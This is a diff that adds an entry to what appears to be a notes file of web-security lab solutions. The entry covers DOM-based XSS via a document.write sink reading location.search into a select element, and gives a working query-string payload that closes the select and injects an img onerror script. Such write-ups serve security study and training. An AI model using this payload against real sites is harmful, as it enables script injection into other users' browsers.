@@ -795,6 +795,17 @@ if (csrf) {
 
 ---
 
+### DOM XSS in document.write sink using location.search inside a select element
+
+**Methodology:** The `storeId` param (from `location.search`) is written via `document.write` into an `<option>` inside a `<select>`. Break out of the select element, then inject an `<img onerror>` payload.
+
+**Payload(s):**
+```
+product?productId=1&storeId="></select><img%20src=1%20onerror=alert(1)>
+```
+
+---
+
 ## Server-side template injection
 
 ### Basic server-side template injection (code context)
